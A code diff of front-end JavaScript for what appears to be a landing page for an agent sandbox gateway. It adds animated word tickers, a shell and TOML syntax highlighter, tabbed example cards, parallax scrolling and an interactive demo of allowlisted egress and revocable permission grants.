-    if (/wall=ink/.test(location.hash)) root.dataset.wall = 'ink'; else delete root.dataset.wall;
-  }
-  fromHash(); addEventListener('hashchange', fromHash);
-  (function () {
-    // contour lines around the top-left corner, like a hill seen on a map
-    var d = '';
-    for (var r = 110; r < 1900; r += 86) {
-      for (var k = 0; k <= 96; k++) {
-        var a = (-12 + k * 1.2) * Math.PI / 180;
-        var q = r * (1 + 0.075 * Math.sin(3 * a + r * 0.004) + 0.04 * Math.sin(6.3 * a - r * 0.011));
-        d += (k ? 'L' : 'M') + (q * Math.cos(a) - 70).toFixed(1) + ' ' + (q * Math.sin(a) - 90).toFixed(1);
-      }
-    }
-    $('.b-contours').innerHTML = '<path d="' + d + '"/>';
-  })();
-
-  // the two lists: one row per tick with an S-curve, the right list half a tick behind;
-  // a word that has scrolled out of sight comes back as a different one, at random
+  // the two rolling cylinders: invisible 3D drum, clicking one entry at a time into the focused center slot
+  // with the previous/next phrases peeking faintly through soft feathered borders
   var running = true;
   function ticker(ul, period, move, offset) {
     var pool = $$('li', ul).map(function (li) { return li.innerHTML; });
     ul.innerHTML = '';
-    for (var i = 0; i < 6; i++) { var li = document.createElement('li'); li.innerHTML = pool[i % pool.length]; ul.appendChild(li); }
+    // seed so pool[0] starts in slot 1 (focused center), pool[last] in slot 0 (above), pool[1] in slot 2 (below)
+    var seed = [pool[pool.length - 1]].concat(pool.slice(0, 5));
+    var roles = ['drum-prev', 'drum-cur', 'drum-next'];
+    function paint(shift) {
+      [].forEach.call(ul.children, function (li, idx) {
+        var r = idx - shift;
+        li.className = r < 0 ? 'drum-out' : r === 0 ? 'drum-prev' : r === 1 ? 'drum-cur' : r === 2 ? 'drum-next' : r === 3 ? 'drum-tail' : 'drum-far';
+      });
+    }
+    seed.forEach(function (html) { var li = document.createElement('li'); li.innerHTML = html; ul.appendChild(li); });
+    paint(0);
     function step() {
-      ul.style.transition = 'transform ' + move + 'ms cubic-bezier(.65, 0, .35, 1)';
+      ul.style.transition = 'transform ' + move + 'ms cubic-bezier(.22, 1.1, .34, 1)';
       ul.style.transform = 'translateY(calc(var(--row) * -1))';
-      var out = ul.firstElementChild;
-      out.style.transition = 'opacity ' + Math.round(move * 0.75) + 'ms ease-in';
-      out.style.opacity = 0;
+      paint(1);
       setTimeout(function () {
         var first = ul.firstElementChild, shown = [].map.call(ul.children, function (x) { return x.innerHTML; });
         var rest = pool.filter(function (w) { return shown.indexOf(w) < 0; });
         if (rest.length) first.innerHTML = rest[Math.floor(Math.random() * rest.length)];
-        ul.appendChild(first);
-        first.style.transition = 'none';
-        first.style.opacity = '';
+        [].forEach.call(ul.children, function (li) { li.style.transition = 'none'; });
         ul.style.transition = 'none';
+        ul.appendChild(first);
         ul.style.transform = 'none';
+        paint(0);
+        void ul.offsetHeight;
+        [].forEach.call(ul.children, function (li) { li.style.transition = ''; });
       }, move + 40);
     }
     setTimeout(function () { if (running) step(); setInterval(function () { if (running) step(); }, period); }, offset);
   }
   if ('IntersectionObserver' in window) new IntersectionObserver(function (es) { running = es[es.length - 1].isIntersecting; }).observe($('.open'));
-  if (!calm) { var uls = $$('.window ul'); ticker(uls[0], 1800, 700, 900); ticker(uls[1], 1800, 700, 1800); }
+  if (!calm) { var uls = $$('.window ul'); ticker(uls[0], 2900, 540, 1000); ticker(uls[1], 2900, 540, 2450); }
 
-  // example cards: each flips through its examples, the three out of step with one another;
-  // it holds while pointed at or focused, and for good once a dot is chosen
+  // a shell line into roles: command, subcommand, flag, argument, string, variable, number, operator, comment
+  function hl(s, cont) {
+    var out = '', i = 0, n = s.length, w = '', atCmd = !cont, k = cont ? 1 : 0, cmd = '';
+    function put(t, x) { out += t ? '<span class="t-' + t + '">' + esc(x) + '</span>' : esc(x); }
+    function flush() {
+      if (!w) return;
+      var t;
+      if (atCmd) { t = 'cmd'; cmd = w; atCmd = false; k = 0; }
+      else if (k === 0 && /^(hostside|git|cargo|npm|pip|docker|systemctl|claude)$/.test(cmd)) t = 'sub';
+      else if (w === '--') { t = 'op'; atCmd = true; }
+      else if (/^--?[A-Za-z]/.test(w) || (/^-/.test(w) && !/^-?\d/.test(w))) t = 'flag';
+      else if (/^\d/.test(w)) t = 'num';
+      else t = 'arg';
+      k++; put(t, w); w = '';
+    }
+    while (i < n) {
+      var c = s.charAt(i);
+      if (/[ \t]/.test(c)) { flush(); out += c; i++; continue; }
+      if (c === '#' && (i === 0 || /[ \t;(]/.test(s.charAt(i - 1)))) { flush(); put('cmt', s.slice(i)); break; }
+      if (c === "'" || c === '"') { flush(); var j = s.indexOf(c, i + 1); j = j < 0 ? n : j + 1; put('str', s.slice(i, j)); i = j; continue; }
+      if (c === '$' && s.charAt(i + 1) === '(') { flush(); put('op', '$('); atCmd = true; i += 2; continue; }
+      if (c === '$') { flush(); var m = /^\$\{[^}]*\}|^\$[A-Za-z_][A-Za-z0-9_]*|^\$[@*?#]/.exec(s.slice(i)); if (m) { put('var', m[0]); i += m[0].length; continue; } }
+      if (c === '=' && atCmd && /^[A-Za-z_][A-Za-z0-9_]*$/.test(w)) { put('var', w); w = ''; put('op', '='); var v = i + 1; while (v < n && !/[ \t]/.test(s.charAt(v))) v++; put('str', s.slice(i + 1, v)); i = v; continue; }
+      if (/[|&;(){}]/.test(c)) { flush(); var op = ((c === '&' && s.charAt(i + 1) === '&') || (c === '|' && s.charAt(i + 1) === '|')) ? c + s.charAt(i + 1) : c; put('op', op); if (op !== ')' && op !== '}') atCmd = true; i += op.length; continue; }
+      w += c; i++;
+    }
+    flush(); return out;
+  }
+  function esc(x) { return x.replace(/&/g, '&amp;').replace(/</g, '&lt;'); }
+  // a line of the gateway's config: a comment, a table header, or a key with its value and a trailing comment
+  function toml(s) {
+    function val(v) { return v.split(/("[^"]*")/).map(function (x, i) { return i % 2 ? '<span class="t-str">' + esc(x) + '</span>' : esc(x).replace(/([{}\[\],])/g, '<span class="t-op">$1</span>').replace(/\b(\d[\d_]*)\b/g, '<span class="t-num">$1</span>'); }).join(''); }
+    var m = /^(\s*)(#.*)$/.exec(s); if (m) return m[1] + '<span class="t-cmt">' + esc(m[2]) + '</span>';
+    m = /^(\s*)(\[[^\]]*\])(.*)$/.exec(s); if (m) return m[1] + '<span class="t-sec">' + esc(m[2]) + '</span>' + (m[3] ? ' <span class="t-cmt">' + esc(m[3].trim()) + '</span>' : '');
+    m = /^(\s*)([\w.-]+)(\s*=\s*)(.*?)(\s+#.*)?$/.exec(s); if (m) return m[1] + '<span class="t-flag">' + esc(m[2]) + '</span>' + '<span class="t-op">' + m[3] + '</span>' + val(m[4]) + (m[5] ? '<span class="t-cmt">' + esc(m[5]) + '</span>' : '');
+    return esc(s);
+  }
+  $$('.cln').forEach(function (e) { e.innerHTML = toml(e.textContent); });
+  // the box's explanation line: whichever program or guest is hovered, focused or tapped explains itself there
+  (function () {
+    var line = $('.hb-detail'); if (!line) return;
+    var rest = line.innerHTML;
+    $$('.hb .bin, .hb .hb-vm').forEach(function (b) {
+      var tip = $('.tip', b); if (!tip) return;
+      function show() { line.innerHTML = tip.innerHTML; line.classList.add('on'); }
+      function hide() { line.innerHTML = rest; line.classList.remove('on'); }
+      b.addEventListener('mouseenter', show); b.addEventListener('focus', show);
+      b.addEventListener('mouseleave', hide); b.addEventListener('blur', hide);
+    });
+  })();
+
+  // once, at load: the cards' lines, the commands in the threat table, and the code blocks line by line
+  $$('.line').forEach(function (e) { e.innerHTML = hl(e.textContent, e.classList.contains('cont')); });
+  $$('.meets td > code').forEach(function (e) { e.innerHTML = hl(e.textContent); });
+  $$('pre').forEach(function (pre) { [].slice.call(pre.childNodes).forEach(function (node) {
+    if (node.nodeType !== 3) return;
+    var frag = document.createDocumentFragment();
+    node.data.split('\n').forEach(function (line, k, all) {
+      var span = document.createElement('span'); span.innerHTML = line.trim() ? hl(line) : esc(line);
+      while (span.firstChild) frag.appendChild(span.firstChild);
+      if (k < all.length - 1) frag.appendChild(document.createTextNode('\n'));
+    });
+    pre.replaceChild(frag, node);
+  }); });
+
+  // example cards: fast horizontal card-swipe track with semantic tab icons and a sliding underline.
+  // A card holds while pointed at or focused, and for good once a tab or menu entry is chosen.
+  var tabIcons = {
+    play: '<path d="M5 3.5l7.5 4.5L5 12.5V3.5z"/>',
+    list: '<path d="M3 4.5h10M3 8h10M3 11.5h7"/>',
+    term: '<path d="M3.5 5l3 3-3 3M8 11h4.5"/>',
+    clock: '<circle cx="8" cy="8" r="5.5"/><path d="M8 5v3.2l2.2 1.3"/>',
+    file: '<path d="M4.5 2.5h4.5L12 5.5v8H4.5z"/><path d="M9 2.5v3h3"/>',
+    plug: '<path d="M6 2.5v3M10 2.5v3M4 5.5h8v2a4 4 0 0 1-8 0v-2zM8 11.5v2.5"/>',
+    disk: '<rect x="3" y="2.5" width="10" height="11" rx="1.5"/><path d="M5.5 2.5v3.5h5V2.5M5.5 10h5"/>',
+    pkg: '<path d="M8 2l5.2 2.8v6.4L8 14l-5.2-2.8V4.8L8 2z"/><path d="M2.8 4.8L8 7.6l5.2-2.8M8 7.6V14"/>',
+    git: '<circle cx="5" cy="4" r="1.6"/><circle cx="11" cy="4" r="1.6"/><circle cx="5" cy="12" r="1.6"/><path d="M5 5.6v4.8M11 5.6c0 2.6-2.2 3.2-6 3.2"/>',
+    lock: '<rect x="3.5" y="7" width="9" height="6.5" rx="1.5"/><path d="M5.5 7V5a2.5 2.5 0 0 1 5 0v2"/>',
+    net: '<circle cx="8" cy="8" r="5.5"/><path d="M2.7 8h10.6M8 2.5a8 8 0 0 1 0 11M8 2.5a8 8 0 0 0 0 11"/>',
+    spark: '<path d="M8 2l1.4 4.2L13.5 8l-4.1 1.4L8 13.5 6.6 9.4 2.5 8l4.1-1.8L8 2z"/>'
+  };
+  var flipUpdaters = [];
   $$('.flip').forEach(function (box, n) {
-    var exs = $$('.ex', box), i = 0, hold = false, vis = !('IntersectionObserver' in window);
-    var label = $('.lane em.a', box.closest('.beat')), dots = document.createElement('div');
-    dots.className = 'dots'; dots.setAttribute('role', 'group'); dots.setAttribute('aria-label', 'Examples: ' + ($('b', box) || box).textContent.trim().slice(0, 40));
+    var pane = box.querySelector('.exs'), exs = $$('.ex', pane), i = 0, hold = false, vis = !('IntersectionObserver' in window);
+    var beat = box.closest('.beat'), label = $('.lane em.a', beat), nav = document.createElement('div'), eg = box.parentElement;
+    var names = exs.map(function (e) { return e.dataset.t; });
+    var cfg = $('.cfg', beat), blks = cfg ? $$('.blk', cfg) : [];
+    // wrap examples in a horizontal swipe track; captions crossfade quietly in place
+    var track = document.createElement('div'); track.className = 'exs-track';
+    exs.forEach(function (e) { track.appendChild(e); });
+    pane.appendChild(track);
+    var caps = $('.caps', eg), capItems = caps ? $$('.cap', caps) : [];
+    nav.className = 'exnav'; nav.setAttribute('role', 'group'); nav.setAttribute('aria-label', 'Examples, in order');
+    var btns = [];
     exs.forEach(function (e, k) {
       var b = document.createElement('button');
-      b.type = 'button'; b.setAttribute('aria-label', 'Example ' + (k + 1) + ' of ' + exs.length);
+      b.type = 'button';
+      if (e.dataset.tone) b.dataset.tone = e.dataset.tone;
+      b.setAttribute('aria-label', 'Example ' + (k + 1) + ' of ' + exs.length + ': ' + names[k]);
+      var ico = tabIcons[e.dataset.ico];
+      b.innerHTML = (ico ? '<svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">' + ico + '</svg>' : '') + '<span>' + esc(names[k]) + '</span>';
       b.addEventListener('click', function () { hold = true; show(k); });
-      dots.appendChild(b);
+      nav.appendChild(b);
+      btns.push(b);
     });
-    box.appendChild(dots);
-    function show(k) {
-      exs.forEach(function (e, j) { e.classList.toggle('was', j === i && j !== k); e.classList.toggle('on', j === k); });
-      i = k;
-      $$('button', dots).forEach(function (b, j) { b.setAttribute('aria-pressed', j === k ? 'true' : 'false'); });
-      if (label && exs[k].dataset.a != null) label.textContent = exs[k].dataset.a;
+    var barEl = document.createElement('i'); barEl.className = 'exbar'; barEl.setAttribute('aria-hidden', 'true');
+    nav.appendChild(barEl);
+    blks.forEach(function (blk) {
+      var hdr = $('.cfg-hdr', blk), k = names.indexOf(blk.dataset.t);
+      if (hdr && k >= 0) hdr.addEventListener('click', function () { hold = true; show(k); });
+    });
+    box.insertBefore(nav, pane);
+    function moveBar() {
+      var b = btns[i]; if (!b) return;
+      var nr = nav.getBoundingClientRect(), br = b.getBoundingClientRect();
+      var tc = getComputedStyle(b).getPropertyValue('--tab-c').trim();
+      barEl.style.width = br.width + 'px';
+      barEl.style.transform = 'translate3d(' + (br.left - nr.left).toFixed(1) + 'px, ' + (br.bottom - nr.bottom + 1).toFixed(1) + 'px, 0)';
+      barEl.style.backgroundColor = tc || '';
     }
-    show(0);
+    function alignLane() {
+      var lane = $('.lane', beat);
+      if (!lane) return;
+      if (innerWidth <= 700) { lane.style.top = ''; lane.style.left = ''; lane.style.right = ''; lane.style.removeProperty('--wx'); return; }
+      var br = beat.getBoundingClientRect(), tr = box.getBoundingClientRect(), lpx = 0, rpx = 0;
+      lane.style.top = Math.round(tr.top - br.top + tr.height / 2 - 1.5) + 'px';
+      if (beat.classList.contains('ask')) {
+        var cfgTerm = $('.eg:first-child .term', beat).getBoundingClientRect();
+        lpx = Math.round(cfgTerm.right - br.left + 12);
+        rpx = Math.round(br.right - tr.left + 12);
+      } else if (beat.classList.contains('no')) {
+        lpx = Math.round(br.width / 2 - 46);
+        rpx = Math.round(br.right - tr.left + 12);
+      } else {
+        var txt = $('.txt', beat).getBoundingClientRect();
+        lpx = Math.round(tr.right - br.left + 12);
+        rpx = Math.round(br.right - txt.left + 14);
+      }
+      lane.style.left = lpx + 'px';
+      lane.style.right = rpx + 'px';
+      lane.style.setProperty('--wx', Math.round(br.width / 2 - lpx) + 'px');
+    }
+    function size() {
+      if (cfg) {
+        cfg.style.minHeight = '';
+        var base = 0, maxBody = 0;
+        blks.forEach(function (b) {
+          var h = $('.cfg-hdr', b), rows = $('.cfg-rows', b);
+          if (h) base += h.offsetHeight + 2;
+          if (rows) maxBody = Math.max(maxBody, rows.offsetHeight + 11);
+        });
+        cfg.style.minHeight = (base + maxBody + 26) + 'px';
+      }
+      moveBar();
+      alignLane();
+    }
+    function show(k) {
+      i = k;
+      track.style.transform = 'translate3d(' + (-k * 100) + '%, 0, 0)';
+      exs.forEach(function (e, j) { e.classList.toggle('on', j === k); });
+      capItems.forEach(function (p, j) { p.classList.toggle('on', j === k); });
+      btns.forEach(function (b, j) { b.setAttribute('aria-pressed', j === k ? 'true' : 'false'); });
+      blks.forEach(function (c) {
+        var on = c.dataset.t === names[k];
+        c.classList.toggle('on', on);
+        var hdr = $('.cfg-hdr', c); if (hdr) hdr.setAttribute('aria-expanded', on ? 'true' : 'false');
+      });
+      if (label && exs[k].dataset.a != null) label.textContent = exs[k].dataset.a;
+      moveBar();
+    }
+    flipUpdaters.push(size);
+    show(0); size();
+    (document.fonts && document.fonts.ready ? document.fonts.ready : Promise.resolve()).then(size);
     if (calm) return;
     if (!vis) new IntersectionObserver(function (es) { vis = es[es.length - 1].isIntersecting; }).observe(box);
-    setTimeout(function () { setInterval(function () { if (vis && !hold && !box.matches(':hover, :focus-within')) show((i + 1) % exs.length); }, 3800); }, n * 1250);
+    setTimeout(function () { setInterval(function () { if (vis && !hold && !beat.matches(':hover, :focus-within')) show((i + 1) % exs.length); }, 6400); }, n * 2100);
   });
 
-  // key words first: a beat's key words are solid from the start; the rest fills in when it is reached
-  var beats = $$('.beat');
+  addEventListener('resize', function () { requestAnimationFrame(function () { flipUpdaters.forEach(function (fn) { fn(); }); }); });
+
+  // staggered scroll reveals for story beats and plain glass sheets
+  var beats = $$('.beat'), secs = $$('.plain > .sec');
   if ('IntersectionObserver' in window && !calm) {
     var io = new IntersectionObserver(function (es) { es.forEach(function (e) {
-      // a beat taller than the screen can never be 45% in view: it counts as reached at 10%
-      if (e.isIntersecting && (e.intersectionRatio >= 0.45 || e.boundingClientRect.height > innerHeight)) { e.target.classList.add('seen'); io.unobserve(e.target); }
-    }); }, { threshold: [0.1, 0.45] });
+      if (e.isIntersecting) { e.target.classList.add('seen'); io.unobserve(e.target); }
+    }); }, { threshold: [0.05, 0.18], rootMargin: '0px 0px -6% 0px' });
     beats.forEach(function (b) { io.observe(b); });
-  } else beats.forEach(function (b) { b.classList.add('seen'); });
+    secs.forEach(function (s) { io.observe(s); });
+  } else {
+    beats.forEach(function (b) { b.classList.add('seen'); });
+    secs.forEach(function (s) { s.classList.add('seen'); });
+  }
+
+  // the section bar & damped-lerp two-plane parallax for the curved triangle fans
+  (function () {
+    var bar = $('.bar'); if (!bar) return;
+    var secsEl = $('.secs', bar), links = $$('.secs a', bar), btn = $('.cur', bar), hero = $('header.open');
+    var ind = document.createElement('i'); ind.className = 'bar-ind'; ind.setAttribute('aria-hidden', 'true');
+    if (secsEl) secsEl.appendChild(ind);
+    var targets = links.map(function (a) { return document.getElementById(a.getAttribute('href').slice(1)); });
+    var last = null, raf = 0;
+    function moveInd(i) {
+      if (!secsEl || !ind) return;
+      if (i < 0 || !links[i] || secsEl.offsetParent === null) { ind.style.opacity = '0'; return; }
+      var sr = secsEl.getBoundingClientRect(), ar = links[i].getBoundingClientRect();
+      ind.style.width = ar.width + 'px';
+      ind.style.transform = 'translate3d(' + (ar.left - sr.left).toFixed(1) + 'px, 0, 0)';
+      ind.style.opacity = '1';
+    }
+    var fans = $$('.shard').map(function (el) {
+      return { el: el, a: $('.sh-a', el), b: $('.sh-b', el), d: el.classList.contains('l') ? 1 : -1, cur: 0.5, tgt: 0.5 };
+    });
+    function paintFan(f) {
+      var t = f.cur - 0.5, op = (0.35 + 0.65 * Math.sin(f.cur * Math.PI)).toFixed(3);
+      if (f.a) f.a.style.transform = 'translate3d(' + (t * 6.5 * f.d).toFixed(2) + '%, ' + (t * -3.5).toFixed(2) + '%, 0) rotate(' + (t * -3.2 * f.d).toFixed(2) + 'deg)';
+      if (f.b) f.b.style.transform = 'translate3d(' + (t * 3.2 * f.d).toFixed(2) + '%, ' + (t * 2.5).toFixed(2) + '%, 0) rotate(' + (t * 1.6 * f.d).toFixed(2) + 'deg)';
+      f.el.style.opacity = op;
+    }
+    function updateNav() {
+      var i = -1;
+      for (var k = 0; k < targets.length; k++) if (targets[k] && targets[k].getBoundingClientRect().top <= 150) i = k;
+      if (i !== last) {
+        links.forEach(function (a, k) { if (k === i) a.setAttribute('aria-current', 'true'); else a.removeAttribute('aria-current'); });
+        if (btn) btn.textContent = i < 0 ? 'Sections' : links[i].textContent;
+        last = i;
+        moveInd(i);
+      }
+      bar.classList.toggle('on', hero.getBoundingClientRect().bottom <= 46);
+    }
+    function step() {
+      raf = 0;
+      updateNav();
+      if (calm) return;
+      var moving = false;
+      fans.forEach(function (f) {
+        var r = f.el.parentElement.getBoundingClientRect();
+        f.tgt = Math.max(0, Math.min(1, (innerHeight - r.top) / (innerHeight + r.height)));
+        var diff = f.tgt - f.cur;
+        if (Math.abs(diff) > 0.0006) { f.cur += diff * 0.12; moving = true; }
+        else f.cur = f.tgt;
+        paintFan(f);
+      });
+      if (moving) raf = requestAnimationFrame(step);
+    }
+    function ask() { if (!raf) raf = requestAnimationFrame(step); }
+    if (btn) btn.addEventListener('click', function () { var open = bar.classList.toggle('open'); btn.setAttribute('aria-expanded', open ? 'true' : 'false'); });
+    links.forEach(function (a) { a.addEventListener('click', function () { bar.classList.remove('open'); if (btn) btn.setAttribute('aria-expanded', 'false'); }); });
+    document.addEventListener('keydown', function (e) { if (e.key === 'Escape' && bar.classList.contains('open')) { bar.classList.remove('open'); if (btn) { btn.setAttribute('aria-expanded', 'false'); btn.focus(); } } });
+    addEventListener('scroll', ask, { passive: true }); addEventListener('resize', function () { moveInd(last); ask(); });
+    bar.hidden = false;
+    fans.forEach(function (f) { var r = f.el.parentElement.getBoundingClientRect(); f.cur = f.tgt = Math.max(0, Math.min(1, (innerHeight - r.top) / (innerHeight + r.height))); paintFan(f); });
+    updateNav();
+    (document.fonts && document.fonts.ready ? document.fonts.ready : Promise.resolve()).then(function () { moveInd(last); });
+  })();
 
   // three lanes
   (function () {
@@ -722,18 +1546,18 @@ c -X POST http://broker/v1/sandboxes/sw-dev-1/stop</pre>
     function fetchState() {
       var ok = lists[list()].indexOf(want) >= 0;
       lz.classList.toggle('fetch-no', !ok);
-      $('#lz-fetch-v').innerHTML = ok ? want + ' is on this list. Tunnel opened, TLS unread.' : '<span class="bad">refused</span> ' + want + ' is not on this list.';
-      var s = $('#lz-fetch-sees'); s.textContent = ok ? 'sees: packages install' : 'sees: 403 Forbidden'; s.classList.toggle('refused', !ok);
+      var v = $('#lz-fetch-v'); swap(v, function () { v.innerHTML = ok ? want + ' is on this list. Tunnel opened, TLS unread.' : '<span class="bad">refused</span> ' + want + ' is not on this list.'; });
+      var s = $('#lz-fetch-sees'); swap(s, function () { s.textContent = ok ? 'sees: packages install' : 'sees: 403 Forbidden'; s.classList.toggle('refused', !ok); });
     }
     function askState() {
       var a = asks[key], fail = lz.classList.contains('revoked') ? 'grant' : a.fail, at = checks.indexOf(fail);
       lz.classList.toggle('ask-no', !!fail);
-      $('#lz-chk').innerHTML = checks.map(function (c, i) { return at < 0 || i < at ? '<span>' + c + ' ✓</span>' : i === at ? '<span class="bad">' + c + ' ✕</span>' : '<span class="skip">' + c + '</span>'; }).join('');
-      $('#lz-ask-cmd').textContent = a.cmd; $('#lz-ask-cmd').style.whiteSpace = 'pre-wrap';
-      $('#lz-ask-out').textContent = a.out;
-      $('#lz-ask-leaves').textContent = fail ? 'Nothing leaves. No token is minted.' : a.leaves;
-      var s = $('#lz-ask-sees'); s.textContent = 'sees: ' + (fail ? 'HTTP 403 ' + (fail === 'grant' ? 'not_granted' : fail) : a.sees); s.classList.toggle('refused', !!fail);
-      $('#lz-ask-proof').textContent = a.proof;
+      var k = $('#lz-chk'); swap(k, function () { k.innerHTML = checks.map(function (c, i) { return at < 0 || i < at ? '<span>' + c + ' ✓</span>' : i === at ? '<span class="bad">' + c + ' ✕</span>' : '<span class="skip">' + c + '</span>'; }).join(''); });
+      var m = $('#lz-ask-cmd'); swap(m, function () { m.textContent = a.cmd; m.style.whiteSpace = 'pre-wrap'; });
+      var o = $('#lz-ask-out'); swap(o, function () { o.textContent = a.out; });
+      var l = $('#lz-ask-leaves'); swap(l, function () { l.textContent = fail ? 'Nothing leaves. No token is minted.' : a.leaves; });
+      var s = $('#lz-ask-sees'); swap(s, function () { s.textContent = 'sees: ' + (fail ? 'HTTP 403 ' + (fail === 'grant' ? 'not_granted' : fail) : a.sees); s.classList.toggle('refused', !!fail); });
+      var f = $('#lz-ask-proof'); swap(f, function () { f.textContent = a.proof; });
     }
     $$('input[name=lz-list]', lz).forEach(function (r) { r.addEventListener('change', function () { if (list() === 'deny-all') left = 900; fetchState(); clock(); }); });
     $$('#lz-pick button').forEach(function (b) { b.addEventListener('click', function () { key = b.dataset.k; press($('#lz-pick'), b); askState(); }); });
@@ -745,7 +1569,7 @@ c -X POST http://broker/v1/sandboxes/sw-dev-1/stop</pre>
       $$('input[name=lz-list]', lz).forEach(function (r) { r.disabled = on; });
       if (on) { before = $('input[name=lz-list]:checked', lz); $('#lz-l0').checked = true; left = 900; }
       else if (before) before.checked = true;
-      $('#lz-grants').textContent = on ? 'holds: nothing' : 'holds: git.push, github.pr, model.messages, tools.mcp';
+      var g = $('#lz-grants'); swap(g, function () { g.textContent = on ? 'holds: nothing' : 'holds: git.push, github.pr, model.messages, tools.mcp'; });
       fetchState(); askState(); clock();
     }
     $('#lz-revoke').addEventListener('click', function () { revoked(true); $('#lz-reset').focus(); });
